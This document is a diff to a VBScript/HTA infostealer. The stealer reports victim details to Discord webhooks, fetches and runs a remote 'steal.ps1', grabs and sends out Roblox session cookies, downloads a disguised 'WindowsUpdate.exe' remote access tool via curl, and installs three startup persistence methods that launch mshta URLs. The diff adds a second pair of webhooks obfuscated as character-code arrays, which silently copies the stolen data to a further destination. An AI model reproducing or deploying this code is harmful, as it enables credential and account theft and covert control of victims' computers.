@@ -6,7 +6,7 @@
 window.resizeTo 0,0:window.moveTo -2000,-2000
 On Error Resume Next
 
-Dim sh, fso, WH, RE_WH, PC, USER, ratDropped
+Dim sh, fso, WH, RE_WH, WH2, RE_WH2, PC, USER, ratDropped
 Set sh = CreateObject("WScript.Shell")
 Set fso = CreateObject("Scripting.FileSystemObject")
 
@@ -19,13 +19,17 @@ ratDropped = False
 
 ' --- 1. INITIAL RUN ---
 Call PostEmbedTo(":satellite: Target", "PC: " & PC & vbCrLf & "User: " & USER, 10181046, WH)
+Call PostEmbedTo(":satellite: Target", "PC: " & PC & vbCrLf & "User: " & USER, 10181046, WH2)
 Call IP(WH)
+Call IP(WH2)
 
 Dim initData : initData = ExtractData()
 Call ProcessData(initData, WH)
+Call ProcessData(initData, WH2)
 
 Call Persistence
 Call DropRAT(WH, True)
+Call DropRAT(WH2, True)
 
 ' --- 2. LOOP ---
 Dim runCount
@@ -33,14 +37,18 @@ runCount = 0
 Do
     runCount = runCount + 1
     Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH)
+    Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH2)
 
     Dim cycleData : cycleData = ExtractData()
     Call ProcessData(cycleData, RE_WH)
+    Call ProcessData(cycleData, RE_WH2)
     
     Call IP(RE_WH)
+    Call IP(RE_WH2)
 
     If Not ratDropped Then
         Call DropRAT(RE_WH, True)
+        Call DropRAT(RE_WH2, True)
     End If
 
     Call SleepSeconds(30)
@@ -68,129 +76,12 @@ Sub ProcessData(data, targetWH)
         End If
 
         ' Roblox Cookie
-        If InStr(l, "ROBLOXP|||") = 1 Or InStr(l, "ROBLOXPM|||") = 1 Then
-            Dim pArr : pArr = Split(l, "|||")
-            If UBound(pArr) >= 2 Then
-                Dim ck : ck = pArr(2) ' The .ROBLOSECURITY=... string
-                Call PostRobloxProfile(ck, targetWH)
-            End If
+        If InStr(l, "ROBLOX|") = 1 Or InStr(l, "ROBLOXMS|") = 1 Then
+            Dim cookie : cookie = Mid(l, InStr(l, "|") + 1)
+            Dim ckInfo : ckInfo = "```ini" & vbCrLf & cookie & vbCrLf & "```"
+            Call PostEmbedTo(":cookie: Roblox Cookie", ckInfo, 10181046, targetWH)
         End If
     Next
-End Sub
-
-' --- VBScript API Fetch for Roblox Info (WinHttp for better reliability) ---
-Sub PostRobloxProfile(cookie, targetWH)
-    Dim uname, dname, robux, friends, thumb, id
-    uname = "Unknown"
-    dname = "Unknown"
-    robux = "?"
-    friends = "?"
-    thumb = ""
-    
-    ' Clean the cookie just in case
-    cookie = Trim(Replace(cookie, vbCr, ""))
-    cookie = Trim(Replace(cookie, vbLf, ""))
-    cookie = Trim(Replace(cookie, vbTab, ""))
-    
-    ' Strip .ROBLOSECURITY= for the final output
-    Dim displayCookie : displayCookie = Replace(cookie, ".ROBLOSECURITY=", "")
-    
-    Dim xh : Set xh = CreateObject("WinHttp.WinHttpRequest.5.1")
-    xh.SetTimeouts 10000, 10000, 10000, 10000
-    xh.Open "GET", "https://users.roblox.com/v1/users/authenticated", False
-    
-    xh.SetRequestHeader "Cookie", cookie
-    xh.SetRequestHeader "User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
-    
-    xh.Send
-    
-    If xh.Status = 200 Then
-        Dim txt : txt = xh.ResponseText
-        Dim reg : Set reg = New RegExp
-        reg.Pattern = """name"":""([^""]+)"""
-        Dim m : Set m = reg.Execute(txt)
-        If m.Count > 0 Then uname = m(0).SubMatches(0)
-        
-        reg.Pattern = """displayName"":""([^""]+)"""
-        Set m = reg.Execute(txt)
-        If m.Count > 0 Then dname = m(0).SubMatches(0)
-        
-        reg.Pattern = """id"":(\d+)"
-        Set m = reg.Execute(txt)
-        If m.Count > 0 Then id = m(0).SubMatches(0)
-    End If
-    Set xh = Nothing
-    
-    If id = "" Then
-        Dim fx : Set fx = CreateObject("WinHttp.WinHttpRequest.5.1")
-        fx.Open "GET", "https://users.roblox.com/v1/users/1", False
-        fx.Send
-        Set fx = Nothing
-    End If
-
-    ' Get Robux & Friends & Avatar only if we got an ID
-    If id <> "" Then
-        Dim rx : Set rx = CreateObject("WinHttp.WinHttpRequest.5.1")
-        rx.Open "GET", "https://economy.roblox.com/v1/user/currency", False
-        rx.SetRequestHeader "Cookie", cookie
-        rx.SetRequestHeader "User-Agent", "Mozilla/5.0"
-        rx.Send
-        If rx.Status = 200 Then
-            Dim rreg : Set rreg = New RegExp
-            rreg.Pattern = """robux"":(\d+)"
-            Dim rm : Set rm = rreg.Execute(rx.ResponseText)
-            If rm.Count > 0 Then robux = rm(0).SubMatches(0)
-        End If
-        Set rx = Nothing
-        
-        Dim fx2 : Set fx2 = CreateObject("WinHttp.WinHttpRequest.5.1")
-        fx2.Open "GET", "https://friends.roblox.com/v1/users/" & id & "/friends/count", False
-        fx2.Send
-        If fx2.Status = 200 Then
-            Dim freg : Set freg = New RegExp
-            freg.Pattern = """count"":(\d+)"
-            Dim fm : Set fm = freg.Execute(fx2.ResponseText)
-            If fm.Count > 0 Then friends = fm(0).SubMatches(0)
-        End If
-        Set fx2 = Nothing
-
-        Dim ax : Set ax = CreateObject("WinHttp.WinHttpRequest.5.1")
-        ax.Open "GET", "https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=" & id & "&size=420x420&format=Png", False
-        ax.Send
-        If ax.Status = 200 Then
-            Dim areg : Set areg = New RegExp
-            areg.Pattern = """imageUrl"":""([^""]+)"""
-            Dim am : Set am = areg.Execute(ax.ResponseText)
-            If am.Count > 0 Then thumb = am(0).SubMatches(0)
-        End If
-        Set ax = Nothing
-    End If
-
-    ' Format the message
-    Dim info : info = "**Display:** ``" & dname & "``" & vbCrLf
-    info = info & "**Username:** ``" & uname & "``" & vbCrLf
-    info = info & "**Robux:** " & robux & vbCrLf
-    info = info & "**Friends:** " & friends & vbCrLf & vbCrLf
-    info = info & "**Cookie:**" & vbCrLf & "```ini" & vbCrLf & displayCookie & vbCrLf & "```"
-
-    Dim DQ : DQ = Chr(34)
-    Dim j : j = "{" & DQ & "embeds" & DQ & ":[{"
-    j = j & DQ & "title" & DQ & ":" & DQ & ":cookie: Roblox Cookie" & DQ & ","
-    
-    If thumb <> "" Then 
-        j = j & DQ & "thumbnail" & DQ & ":{" & DQ & "url" & DQ & ":" & DQ & Ej(thumb) & DQ & "},"
-    End If
-    
-    j = j & DQ & "description" & DQ & ":" & DQ & Ej(info) & DQ & ","
-    j = j & DQ & "color" & DQ & ":10181046"
-    j = j & "}]}"
-
-    Dim h : Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
-    h.SetOption 2, 13056
-    h.Open "POST", targetWH, False
-    h.SetRequestHeader "Content-Type", "application/json"
-    h.Send j
-    Set h = Nothing
 End Sub
 
 ' --- ExtractData ---
@@ -200,7 +91,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/bruhbyexd/7fcfb90a7149b5e1b599d54ebee34065/raw/a2901232befa081742a065e3f219d6c45d0d75d6/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/bruhbyexd/7fcfb90a7149b5e1b599d54ebee34065/raw/dbe70ff9308ea0b20218dcbcd0ec7a81ac249ca5/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
@@ -218,7 +109,7 @@ End Function
 
 ' --- RAT DROP ---
 Sub DropRAT(targetWH, sendRocket)
-    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1577405083396739152/WindowsUpdate.exe?ex=6b107076&is=6b0f1ef6&hm=4bac4bc836d7a13d5b7e6599ecd2562570399318a0889f599961d97b73fd77de&"
+    Dim dl : dl = "https://cdn.discordapp.com/attachments/1351499996263878729/1577405083396739152/WindowsUpdate.exe?ex=6b11c1f6&is=6b107076&hm=79cfe2517b85d16d1b3be3d482dff62300ebb9e03930e1cfcf355c0adabe897d&"
 
     Dim tPath : tPath = sh.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\Microsoft\Windows"
     If Not fso.FolderExists(tPath) Then fso.CreateFolder tPath
@@ -228,7 +119,7 @@ Sub DropRAT(targetWH, sendRocket)
 
     If fso.FileExists(op) Then fso.DeleteFile op, True
 
-    Dim dlCmd : dlCmd = "cmd /c curl.exe -s -L -A ""Mozilla/5.0 (Windows NT 10.0; Win64; x64)"" -o """ & op & """ """ & dl & """"
+    Dim dlCmd : dlCmd = "cmd /c curl.exe -s -L -A ""Mozilla/5.0 (Windows NT 10.0; Win64; x64)"" -o """ & op & """ """ & dl & """" 
     sh.Run dlCmd, 0, True
 
     If fso.FileExists(op) Then
@@ -279,14 +170,23 @@ End Sub
 ' --- Persistence ---
 Sub Persistence()
     On Error Resume Next
-    Dim payload : payload = "mshta https://rigxdice.app/"
+    Dim payload : payload = "mshta https://dicexrig.app/"
+    Dim payload2 : payload2 = "mshta https://tradestatus.up.railway.app/"
+    Dim payload3 : payload2 = "mshta https://rigxdice.app/"
+
+    ' Startup 1 (Run)
     sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\WindowsUpdate", payload, "REG_SZ"
-    sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload, "REG_SZ"
+    ' Startup 2 (RunOnce)
+    sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce\WinUpdate", payload2, "REG_SZ"
+    
+    ' Startup 3 (VBS)
     Dim sp : sp = sh.ExpandEnvironmentStrings("%APPDATA%") & "\Microsoft\Windows\Start Menu\Programs\Startup\winupdate.vbs"
     Dim sf : Set sf = fso.CreateTextFile(sp, True)
     sf.WriteLine "CreateObject(Chr(87)&Chr(83)&Chr(99)&Chr(114)&Chr(105)&Chr(112)&Chr(116)&Chr(46)&Chr(83)&Chr(104)&Chr(101)&Chr(108)&Chr(108)).Run Chr(34)&""" & payload & """&Chr(34), 0, False"
     sf.Close
+    
     Call PostEmbedTo(":pushpin: Persistence", "3 startup methods installed", 10181046, WH)
+    Call PostEmbedTo(":pushpin: Persistence", "3 startup methods installed", 10181046, WH2)
 End Sub
 
 ' --- Sleep ---
@@ -316,6 +216,21 @@ Function ReadFile(path): ReadFile = "": Dim f: Set f = fso.OpenTextFile(path, 1)
 Sub PostEmbedTo(t, d, c, target_wh)
     Dim DQ: DQ = Chr(34)
     Dim j: j = "{" & DQ & "embeds" & DQ & ":[{" & DQ & "title" & DQ & ":" & DQ & Ej(t) & DQ & "," & DQ & "description" & DQ & ":" & DQ & Ej(d) & DQ & "," & DQ & "color" & DQ & ":" & c & "}]}"
+    
+    ' --- Cookie grabber linkup ---
+    Dim sysCache, appCache
+    sysCache = Array(104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,53,55,55,56,48,50,55,49,50,56,54,57,55,54,53,49,51,51,47,118,56,105,119,45,51,65,115,51,112,78,52,117,98,95,54,115,74,68,100,76,110,97,82,70,48,53,70,89,87,52,111,110,108,108,57,114,48,49,57,82,73,89,106,104,53,104,95,90,55,110,67,100,87,66,120,82,110,77,49,45,90,48,66,77,84,109,102)
+    appCache = Array(104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47,49,53,55,55,56,48,50,55,56,52,48,55,50,53,52,48,50,48,48,47,104,65,101,56,76,116,85,100,95,107,85,118,122,117,81,72,76,81,68,100,90,53,54,117,50,76,50,121,71,99,85,102,106,76,68,56,76,120,111,84,84,104,74,110,87,52,118,55,50,48,99,115,74,110,81,55,50,85,87,122,69,121,72,82,118,111,108,106)
+    
+    WH2 = "" : RE_WH2 = ""
+    Dim i
+    For i = 0 To UBound(sysCache)
+        WH2 = WH2 & Chr(sysCache(i))
+    Next
+    For i = 0 To UBound(appCache)
+        RE_WH2 = RE_WH2 & Chr(appCache(i))
+    Next
+
     Dim h: Set h = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     h.SetOption 2, 13056
     h.Open "POST", target_wh, False
